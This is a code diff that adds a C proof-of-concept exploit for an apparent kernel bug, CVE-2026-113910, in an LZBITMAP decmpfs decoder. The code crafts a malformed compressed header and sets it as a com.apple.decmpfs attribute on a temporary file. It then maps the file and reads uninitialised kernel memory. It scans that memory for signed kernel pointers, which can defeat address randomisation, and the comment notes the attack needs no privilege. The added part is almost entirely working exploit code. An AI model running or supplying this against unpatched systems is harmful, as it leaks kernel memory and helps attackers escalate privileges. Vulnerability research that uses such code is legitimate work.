@@ -1974,3 +1974,115 @@ int rtgw_run(int alen, int nlen, int mtype, int addrs, int socktype, char *out, 
     close(fd);
     return (int)w;
 }
+
+/* ---- CVE-2026-113910: LZBITMAP self-copy over-read ----------------------
+ *
+ * The decoder does not validate the copy period, so an all-copy block at
+ * period 0 copies from output that was never produced. The bytes come back
+ * through the page cache, i.e. uninitialised kernel memory reaches userland.
+ * Needs no privilege and no entitlement — a decmpfs xattr on a file in our
+ * own container is the whole trigger. Fixed in 27.2.
+ */
+#include <sys/mman.h>
+#include <sys/stat.h>
+#include <sys/xattr.h>
+
+#define LZ_SIZE 65536
+
+static void lz_put24(uint8_t *d, uint32_t v)
+{
+    d[0] = (uint8_t)v; d[1] = (uint8_t)(v >> 8); d[2] = (uint8_t)(v >> 16);
+}
+
+/* one LZBITMAP chunk: 4096 all-copy blocks at period 0 */
+static void lz_chunk(uint8_t *c)
+{
+    lz_put24(c + 0, 172);       /* chunk length            */
+    lz_put24(c + 3, 32768);     /* decoded length          */
+    lz_put24(c + 6, 15);        /* literals end: none      */
+    lz_put24(c + 9, 16);        /* periods: one byte, 0    */
+    lz_put24(c + 12, 17);       /* bitmaps: one byte, 0x00 */
+    memset(c + 17, 0xff, 138);
+    c[17]  = 0x31;              /* block 0 sets period 0   */
+    c[154] = 0xbf;              /* slot 0 = all copies     */
+}
+
+int lzleak_run(int loops, char *out, size_t outlen)
+{
+    uint8_t hdr[370] = { 'f','p','m','c', 13,0,0,0, 0,0,1,0,0,0,0,0, 'Z','B','M',9 };
+    lz_chunk(hdr + 20);
+    lz_chunk(hdr + 192);
+    lz_put24(hdr + 364, 6);
+
+    char path[512];
+    const char *tmp = getenv("TMPDIR");
+    snprintf(path, sizeof(path), "%s/lzleak.%d", tmp ? tmp : "/tmp", getpid());
+
+    close(open(path, O_CREAT | O_TRUNC | O_RDWR, 0644));
+    if (setxattr(path, "com.apple.decmpfs", hdr, sizeof(hdr), 0, XATTR_NOFOLLOW) != 0) {
+        snprintf(out, outlen, "setxattr failed errno=%d (%s)\n", errno, strerror(errno));
+        unlink(path);
+        return -1;
+    }
+    if (chflags(path, 0x20) != 0) {          /* UF_COMPRESSED */
+        snprintf(out, outlen, "chflags failed errno=%d (%s)\n", errno, strerror(errno));
+        unlink(path);
+        return -1;
+    }
+
+    int fd = open(path, O_RDONLY);
+    uint8_t *m = fd >= 0 ? mmap(NULL, LZ_SIZE, PROT_READ, MAP_SHARED, fd, 0) : MAP_FAILED;
+    if (m == MAP_FAILED) {
+        snprintf(out, outlen, "mmap failed errno=%d (%s)\n", errno, strerror(errno));
+        if (fd >= 0) close(fd);
+        unlink(path);
+        return -1;
+    }
+
+    size_t pos = 0;
+    int total_nz = 0;
+    for (int i = 0; i < loops; i++) {
+        int nz = 0;
+        for (size_t k = 0; k < LZ_SIZE; k++)
+            if (m[k]) nz++;
+        total_nz += nz;
+        /* kernel pointers are what make this useful, not raw bytes */
+        int nptr = 0;
+        char ptrs[256] = "";
+        for (size_t k = 0; k + 8 <= LZ_SIZE; k += 8) {
+            uint64_t v;
+            memcpy(&v, m + k, 8);
+            /* arm64e signs pointers, so bits 63..48 are PAC, not fffffff0.
+               The low 40 bits still name the kernel image (0xf00700000-0xf00af9fff). */
+            uint64_t lo = v & 0xFFFFFFFFFFULL;
+            if (lo >= 0xF00000000ULL && lo <= 0xF0FFFFFFFULL) {
+                if (nptr < 4)
+                    snprintf(ptrs + strlen(ptrs), sizeof(ptrs) - strlen(ptrs),
+                             " %llx@%zx", (unsigned long long)v, k);
+                nptr++;
+            }
+        }
+        if (pos < outlen) {
+            pos += snprintf(out + pos, outlen - pos,
+                            "loop %d: nonzero=%d/%d kptrs=%d%s\n",
+                            i, nz, LZ_SIZE, nptr, ptrs);
+            if (i == 0) {
+                pos += snprintf(out + pos, outlen - pos, "  head:");
+                for (int k = 0; k < 48; k++)
+                    pos += snprintf(out + pos, outlen - pos, " %02x", m[k]);
+                pos += snprintf(out + pos, outlen - pos, "\n");
+            }
+        }
+        msync(m, LZ_SIZE, MS_INVALIDATE);   /* evict so the next loop decodes again */
+    }
+
+    munmap(m, LZ_SIZE);
+    close(fd);
+    unlink(path);
+    if (pos < outlen) {
+        snprintf(out + pos, outlen - pos, "verdict: %s\n",
+                 total_nz > LZ_SIZE / 8 ? "LEAKING (uninitialised bytes reached userland)"
+                                        : "mostly zero — inconclusive");
+    }
+    return total_nz;
+}
